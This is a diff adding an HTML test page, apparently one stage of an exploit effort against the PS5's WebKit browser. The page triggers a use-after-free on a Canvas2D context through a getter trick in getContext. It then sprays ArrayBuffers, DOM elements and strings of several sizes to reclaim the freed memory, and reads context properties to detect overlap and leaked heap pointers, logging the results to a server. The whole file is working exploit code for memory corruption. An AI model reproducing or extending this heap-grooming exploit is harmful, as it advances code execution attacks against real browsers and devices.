@@ -1,0 +1,276 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S24</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S24: Cross-Type ArrayBuffer Spray — find context size</h2>
+<p style="color:#ff0">Goal: replace freed Canvas2D context with ArrayBuffer data</p>
+<p style="color:#ff0">If lineWidth reads OUR marker pattern — cross-type overlap!</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: Size scan 64-1024</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: Heavy spray 256</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: Heavy spray 384</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: Heavy spray 512</button>
+<button id="b5" onclick="testE()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">E: Object spray</button>
+<button id="b6" onclick="testF()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">F: String spray</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+function f64hex(v){
+  var buf=new ArrayBuffer(8);
+  new Float64Array(buf)[0]=v;
+  var u=new Uint32Array(buf);
+  return hex32(u[1])+hex32(u[0]);
+}
+
+function triggerUAF(){
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  return dCtx;
+}
+
+function readState(dCtx){
+  var result={};
+  try{result.lineWidth=dCtx.lineWidth;}catch(e){result.lineWidth="ERR:"+e.message;}
+  try{result.miterLimit=dCtx.miterLimit;}catch(e){result.miterLimit="ERR";}
+  try{result.globalAlpha=dCtx.globalAlpha;}catch(e){result.globalAlpha="ERR";}
+  try{result.shadowBlur=dCtx.shadowBlur;}catch(e){result.shadowBlur="ERR";}
+  try{result.shadowOffsetX=dCtx.shadowOffsetX;}catch(e){result.shadowOffsetX="ERR";}
+  try{result.lineDashOffset=dCtx.lineDashOffset;}catch(e){result.lineDashOffset="ERR";}
+  return result;
+}
+
+// === A: Scan multiple AB sizes ===
+function testA(){
+  L("=== S24-A: ArrayBuffer size scan ===");
+  var sizes=[48,64,80,96,112,128,144,160,176,192,208,224,240,256,288,320,352,384,448,512,640,768,1024];
+
+  for(var si=0;si<sizes.length;si++){
+    var size=sizes[si];
+    var dCtx=triggerUAF();
+    if(!dCtx){L("A: UAF fail at size="+size);continue;}
+
+    // Spray ArrayBuffers of this size
+    var abs=[];
+    var marker=0xDEAD0000+size;
+    for(var i=0;i<50;i++){
+      var ab=new ArrayBuffer(size);
+      var v=new Uint32Array(ab);
+      // Fill with marker pattern including index
+      for(var j=0;j<v.length;j++){
+        v[j]=marker+j;
+      }
+      abs.push(ab);
+    }
+
+    // Try to read state
+    try{
+      var lw=dCtx.lineWidth;
+      var lwHex=f64hex(lw);
+      // Check if it matches any default or our marker
+      var isDefault=(lw===1); // default lineWidth
+      var isMarker=(lwHex.indexOf("dead")>=0 || lwHex.indexOf("DEAD")>=0);
+      var isNonDefault=(!isDefault && lw!==0 && !isNaN(lw));
+
+      if(isMarker){
+        L("A: *** HIT size="+size+" lw="+lw+" hex="+lwHex+" ***");
+      }else if(isNonDefault && lw<8800){
+        L("A: INTERESTING size="+size+" lw="+lw+" hex="+lwHex);
+      }else if(isDefault){
+        L("A: size="+size+" lw=1 (default, miss)");
+      }else{
+        L("A: size="+size+" lw="+lw+" hex="+lwHex);
+      }
+    }catch(e){
+      L("A: size="+size+" READ CRASH: "+e.message);
+    }
+
+    // Cleanup
+    abs=null;
+  }
+  L("=== S24-A DONE ===");
+}
+
+// === B: Heavy spray of specific size (256) ===
+function testB(){doHeavySpray(256,"B");}
+function testC(){doHeavySpray(384,"C");}
+function testD(){doHeavySpray(512,"D");}
+
+function doHeavySpray(size, tag){
+  L("=== S24-"+tag+": Heavy spray size="+size+" ===");
+
+  var dCtx=triggerUAF();
+  if(!dCtx){L(tag+": UAF fail");return;}
+
+  // Heavy spray — 200 ArrayBuffers
+  var abs=[];
+  for(var i=0;i<200;i++){
+    var ab=new ArrayBuffer(size);
+    var v=new Float64Array(ab);
+    // Fill with distinguishable float64 values
+    // Use specific pattern: each AB has its own marker
+    for(var j=0;j<v.length;j++){
+      // Store AB index in high bits, element index in low bits
+      v[j]=1000000+i*1000+j;
+    }
+    abs.push(ab);
+  }
+  L(tag+": sprayed 200 x "+size+" bytes");
+
+  // Read all state fields
+  try{
+    var lw=dCtx.lineWidth;
+    var ml=dCtx.miterLimit;
+    var ga=dCtx.globalAlpha;
+    var sb=dCtx.shadowBlur;
+    var sox=dCtx.shadowOffsetX;
+    var soy=dCtx.shadowOffsetY;
+    var ldo=dCtx.lineDashOffset;
+
+    L(tag+": lw="+lw+" hex="+f64hex(lw));
+    L(tag+": ml="+ml+" hex="+f64hex(ml));
+    L(tag+": ga="+ga+" hex="+f64hex(ga));
+    L(tag+": sb="+sb+" hex="+f64hex(sb));
+    L(tag+": sox="+sox+" hex="+f64hex(sox));
+    L(tag+": soy="+soy+" hex="+f64hex(soy));
+    L(tag+": ldo="+ldo+" hex="+f64hex(ldo));
+
+    // Check if any value looks like our marker (1000000+i*1000+j)
+    var vals=[lw,ml,ga,sb,sox,soy,ldo];
+    var names=["lw","ml","ga","sb","sox","soy","ldo"];
+    for(var i=0;i<vals.length;i++){
+      if(vals[i]>=1000000 && vals[i]<1200000){
+        var abIdx=Math.floor((vals[i]-1000000)/1000);
+        var elIdx=Math.round((vals[i]-1000000)%1000);
+        L(tag+": *** CROSS-TYPE HIT! "+names[i]+"="+vals[i]+" ab="+abIdx+" el="+elIdx+" ***");
+      }
+    }
+
+    // Also check for pointer-like values via Uint32
+    var allVals=[lw,ml,ga,sb,sox,soy,ldo];
+    for(var i=0;i<allVals.length;i++){
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=allVals[i];
+      var u=new Uint32Array(buf);
+      var hi=u[1]>>>0;
+      // PS5 heap pointers: 0x0000XXXX or 0x00007fXX
+      if(hi>0 && hi<0x10000){
+        L(tag+": *** POSSIBLE PTR "+names[i]+": "+hex32(u[1])+hex32(u[0])+" ***");
+      }
+    }
+
+    // Try string fields — they go through different getters
+    try{
+      var fs=dCtx.fillStyle;
+      L(tag+": fillStyle='"+String(fs).substring(0,50)+"' type="+typeof fs);
+    }catch(e){L(tag+": fillStyle ERR: "+e.message);}
+
+    try{
+      var font=dCtx.font;
+      L(tag+": font='"+String(font).substring(0,50)+"'");
+    }catch(e){L(tag+": font ERR: "+e.message);}
+
+  }catch(e){L(tag+": READ CRASH: "+e.message);}
+
+  abs=null;
+  L("=== S24-"+tag+" DONE ===");
+}
+
+// === E: Object/DOM spray ===
+function testE(){
+  L("=== S24-E: Object spray ===");
+
+  var dCtx=triggerUAF();
+  if(!dCtx){L("E: UAF fail");return;}
+
+  // Spray with DOM elements (each has C++ backing with vtable pointers)
+  var elements=[];
+  for(var i=0;i<200;i++){
+    var el=document.createElement("div");
+    el.id="spray_"+i;
+    el.className="marker_"+i;
+    el.textContent="data_"+i+"_SPRAY";
+    el.style.cssText="width:"+i+"px;height:"+i+"px;position:absolute;left:-9999px";
+    document.body.appendChild(el);
+    elements.push(el);
+  }
+  L("E: sprayed 200 div elements");
+
+  try{
+    var lw=dCtx.lineWidth;
+    L("E: lw="+lw+" hex="+f64hex(lw));
+    var ml=dCtx.miterLimit;
+    L("E: ml="+ml+" hex="+f64hex(ml));
+    var ga=dCtx.globalAlpha;
+    L("E: ga="+ga+" hex="+f64hex(ga));
+
+    try{
+      var fs=dCtx.fillStyle;
+      L("E: fillStyle='"+String(fs).substring(0,80)+"'");
+    }catch(e){L("E: fillStyle: "+e.message);}
+
+    try{
+      var font=dCtx.font;
+      L("E: font='"+String(font).substring(0,80)+"'");
+    }catch(e){L("E: font: "+e.message);}
+  }catch(e){L("E: "+e.message);}
+
+  // Cleanup
+  for(var i=0;i<elements.length;i++){
+    try{document.body.removeChild(elements[i]);}catch(e){}
+  }
+  elements=null;
+  L("=== S24-E DONE ===");
+}
+
+// === F: String spray ===
+function testF(){
+  L("=== S24-F: String spray ===");
+
+  var dCtx=triggerUAF();
+  if(!dCtx){L("F: UAF fail");return;}
+
+  // Spray with strings of various sizes (WTF::String has specific internal layout)
+  var strings=[];
+  for(var i=0;i<500;i++){
+    // Create strings of specific sizes that might match context object size
+    var s="";
+    for(var j=0;j<128;j++) s+=String.fromCharCode(0x4100+((i+j)&0xFF));
+    strings.push(s);
+    // Also force allocation via concat
+    strings.push(s+s);
+    // Also intern
+    strings.push(JSON.stringify({k:s}));
+  }
+  L("F: sprayed 1500 strings");
+
+  try{
+    var lw=dCtx.lineWidth;
+    L("F: lw="+lw+" hex="+f64hex(lw));
+    var ml=dCtx.miterLimit;
+    L("F: ml="+ml+" hex="+f64hex(ml));
+
+    try{
+      var fs=dCtx.fillStyle;
+      L("F: fillStyle='"+String(fs).substring(0,100)+"' type="+typeof fs);
+    }catch(e){L("F: fillStyle: "+e.message);}
+
+    try{
+      var font=dCtx.font;
+      L("F: font='"+String(font).substring(0,100)+"'");
+    }catch(e){L("F: font: "+e.message);}
+  }catch(e){L("F: "+e.message);}
+
+  strings=null;
+  L("=== S24-F DONE ===");
+}
+</script>
+</body>
+</html>
